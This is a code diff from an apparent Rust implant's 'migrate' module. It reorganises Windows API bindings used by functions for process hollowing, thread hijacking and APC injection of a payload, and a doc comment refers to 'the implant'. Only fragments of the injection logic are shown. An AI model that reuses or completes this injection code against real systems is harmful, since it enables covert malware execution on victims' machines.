@@ -200,66 +200,59 @@ mod windows {
     }
 
 #[cfg(windows)]
-pub mod kernel32 {
-    extern "system" {
-        pub fn OpenProcess(access: u32, inherit: i32, pid: u32) -> *mut c_void;
-        pub fn CloseHandle(object: *mut c_void) -> i32;
-        pub fn VirtualAllocEx(
-            process: *mut c_void,
-            address: *mut c_void,
-            size: usize,
-            allocation_type: u32,
-            protect: u32,
-        ) -> *mut c_void;
-        pub fn WriteProcessMemory(
-            process: *mut c_void,
-            address: *mut c_void,
-            buffer: *const c_void,
-            size: usize,
-            written: *mut usize,
-        ) -> i32;
-        pub fn CreateRemoteThread(
-            process: *mut c_void,
-            thread_attributes: *mut c_void,
-            stack_size: usize,
-            start: *mut c_void,
-            parameter: *mut c_void,
-            flags: u32,
-            thread_id: *mut u32,
-        ) -> *mut c_void;
-        pub fn CreateProcessW(
-            application_name: *const u16,
-            command_line: *mut u16,
-            process_attributes: *mut c_void,
-            thread_attributes: *mut c_void,
-            inherit_handles: i32,
-            creation_flags: u32,
-            environment: *mut c_void,
-            current_directory: *const u16,
-            startup_info: *mut StartupInfoW,
-            process_information: *mut ProcessInformation,
-        ) -> i32;
-        pub fn ResumeThread(thread: *mut c_void) -> u32;
-        pub fn SuspendThread(thread: *mut c_void) -> u32;
-        pub fn OpenThread(access: u32, inherit: i32, thread_id: u32) -> *mut c_void;
-        pub fn CreateToolhelp32Snapshot(flags: u32, process_id: u32) -> *mut c_void;
-        pub fn Thread32First(snapshot: *mut c_void, entry: *mut ThreadEntry32) -> i32;
-        pub fn Thread32Next(snapshot: *mut c_void, entry: *mut ThreadEntry32) -> i32;
-        pub fn GetLastError() -> u32;
-        pub fn SetThreadContext(thread: *mut c_void, context: *const c_void) -> i32;
-        pub fn GetThreadContext(thread: *mut c_void, context: *mut c_void) -> i32;
-        pub fn QueueUserAPC(apc: *mut c_void, thread: *mut c_void, parameter: usize) -> u32;
-        pub fn VirtualFreeEx(process: *mut c_void, address: *mut c_void, size: usize, free_type: u32) -> i32;
-        pub fn VirtualProtect(address: *mut c_void, size: usize, protect: u32, old: *mut u32) -> i32;
-        pub fn LoadLibraryA(name: *const u8) -> *mut c_void;
-        pub fn GetProcAddress(module: *mut c_void, name: *const u8) -> *mut c_void;
-     
-    }
-    
-    
-    #[cfg(windows)]
-    pub mod ntdll {
-        use std::os::raw::c_void;
+extern "system" {
+    pub fn OpenProcess(access: u32, inherit: i32, pid: u32) -> *mut c_void;
+    pub fn CloseHandle(object: *mut c_void) -> i32;
+    pub fn VirtualAllocEx(
+        process: *mut c_void,
+        address: *mut c_void,
+        size: usize,
+        allocation_type: u32,
+        protect: u32,
+    ) -> *mut c_void;
+    pub fn WriteProcessMemory(
+        process: *mut c_void,
+        address: *mut c_void,
+        buffer: *const c_void,
+        size: usize,
+        written: *mut usize,
+    ) -> i32;
+    pub fn CreateRemoteThread(
+        process: *mut c_void,
+        thread_attributes: *mut c_void,
+        stack_size: usize,
+        start: *mut c_void,
+        parameter: *mut c_void,
+        flags: u32,
+        thread_id: *mut u32,
+    ) -> *mut c_void;
+    pub fn CreateProcessW(
+        application_name: *const u16,
+        command_line: *mut u16,
+        process_attributes: *mut c_void,
+        thread_attributes: *mut c_void,
+        inherit_handles: i32,
+        creation_flags: u32,
+        environment: *mut c_void,
+        current_directory: *const u16,
+        startup_info: *mut StartupInfoW,
+        process_information: *mut ProcessInformation,
+    ) -> i32;
+    pub fn ResumeThread(thread: *mut c_void) -> u32;
+    pub fn SuspendThread(thread: *mut c_void) -> u32;
+    pub fn OpenThread(access: u32, inherit: i32, thread_id: u32) -> *mut c_void;
+    pub fn CreateToolhelp32Snapshot(flags: u32, process_id: u32) -> *mut c_void;
+    pub fn Thread32First(snapshot: *mut c_void, entry: *mut ThreadEntry32) -> i32;
+    pub fn Thread32Next(snapshot: *mut c_void, entry: *mut ThreadEntry32) -> i32;
+    pub fn GetLastError() -> u32;
+    pub fn SetThreadContext(thread: *mut c_void, context: *const c_void) -> i32;
+    pub fn GetThreadContext(thread: *mut c_void, context: *mut c_void) -> i32;
+    pub fn QueueUserAPC(apc: *mut c_void, thread: *mut c_void, parameter: usize) -> u32;
+    pub fn VirtualFreeEx(process: *mut c_void, address: *mut c_void, size: usize, free_type: u32) -> i32;
+    pub fn VirtualProtect(address: *mut c_void, size: usize, protect: u32, old: *mut u32) -> i32;
+    pub fn LoadLibraryA(name: *const u8) -> *mut c_void;
+    pub fn GetProcAddress(module: *mut c_void, name: *const u8) -> *mut c_void;
+ 
 }
 
     extern "system" {
@@ -552,9 +545,8 @@ pub mod kernel32 {
 /// process never runs the payload; only the hollowed shell does.
 #[cfg(windows)]
 pub fn hollow(target: u32, payload: &[u8]) -> Result<Report, String> {
-    use crate::migrate::kernel32::*;
-        use self::*;
-    use crate::migrate::ntdll::NtUnmapViewOfSection;
+            use self::*;
+    use self::ntdll::NtUnmapViewOfSection;
     let mut si = StartupInfoW::default();
     let mut pi = ProcessInformation::default();
     let mut cmd = [0u16; 512];
@@ -592,8 +584,7 @@ pub fn hollow(target: u32, payload: &[u8]) -> Result<Report, String> {
 /// the implant.
 #[cfg(windows)]
 pub fn hijack(thread: u32, payload: &[u8]) -> Result<Report, String> {
-    use crate::migrate::kernel32::*;
-        use self::*;
+            use self::*;
     let h = unsafe { OpenThread(0x0002, 0, thread) };
     if h.is_null() {
         return Err(last_error());
@@ -620,8 +611,7 @@ pub fn hijack(thread: u32, payload: &[u8]) -> Result<Report, String> {
 /// payload runs when the thread enters an alertable wait.
 #[cfg(windows)]
 pub fn apc(thread: u32, payload: &[u8]) -> Result<Report, String> {
-    use crate::migrate::kernel32::*;
-        use self::*;
+            use self::*;
     let h = unsafe { OpenThread(0x0002, 0, thread) };
     if h.is_null() {
         return Err(last_error());
